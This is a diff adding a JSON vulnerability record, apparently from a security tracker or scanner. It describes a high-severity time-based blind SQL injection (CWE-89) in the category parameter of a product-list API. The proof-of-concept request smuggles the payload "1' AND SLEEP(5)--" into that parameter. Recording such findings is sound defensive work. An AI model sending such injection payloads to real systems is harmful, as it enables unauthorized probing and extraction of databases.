@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0011",
+  "vuln_type": "sql_injection",
+  "cwe": "CWE-89",
+  "title": "商品列表接口时间盲注",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "app.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://app.example.com/api/items?category=1%27%20AND%20SLEEP(5)--",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://app.example.com/"
+    },
+    "query": {"category": "1' AND SLEEP(5)--"},
+    "client_ip": "203.0.113.12"
+  },
+  "description": "category 参数拼接 SQL，可时间盲注"
+}
